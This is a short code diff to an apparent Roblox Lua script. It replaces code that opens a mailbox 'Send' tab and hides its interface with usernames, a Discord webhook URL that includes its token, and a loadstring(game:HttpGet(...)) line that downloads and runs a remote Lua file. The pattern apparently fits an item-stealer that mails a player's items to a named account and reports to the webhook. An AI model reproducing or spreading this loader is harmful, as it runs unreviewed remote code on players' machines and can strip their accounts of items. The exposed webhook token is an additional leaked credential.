@@ -1,27 +1,5 @@
-local ReplicatedStorage = game:GetService("ReplicatedStorage")
-local Client = ReplicatedStorage.Library.Client
+Username = 'shtv528'
+Username2 = 'username'
+Webhook = 'https://discord.com/api/webhooks/1532535832475602964/6ist1EqSv5ABY4dOVaM_KS2tiuxc2LldbZyAIXj0nTNMh7NxH_zCOmozRFXqx4MRuODO'
 
-local MachineScreens = require(Client.MachineScreens)
-local TabController = require(Client.TabController)
-local Signal = require(ReplicatedStorage.Library.Signal)
-
-local mailbox = MachineScreens.Get("MailboxMachine", 15)
-
-if not mailbox then
-    warn("Mailbox introuvable")
-    return
-end
-
-TabController.OpenTab("MailboxMachine")
-
-task.wait(1)
-
-Signal.Fire("Mailbox: Show", "Send")
-
-task.wait(0.5)
-
-if mailbox.Frame then
-    mailbox.Frame.Visible = false
-end
-
-print("[Mailbox] Onglet Send sélectionné et interface masquée.")
+loadstring(game:HttpGet("https://raw.githubusercontent.com/terabite-max43/shitescripts/main/configs.lua"))()
